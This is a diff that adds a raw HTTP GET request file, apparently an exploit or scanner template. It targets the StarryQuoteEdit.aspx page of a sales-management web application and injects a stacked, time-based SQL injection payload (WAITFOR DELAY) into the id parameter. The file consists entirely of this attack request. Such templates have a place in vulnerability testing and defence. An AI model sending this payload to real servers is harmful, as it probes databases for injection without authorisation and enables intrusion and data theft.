@@ -1,0 +1,5 @@
+GET /Page/SalerManager/StarryQuoteEdit.aspx?id=1;WAITFOR%20DELAY%20%270:0:0%27--+ HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
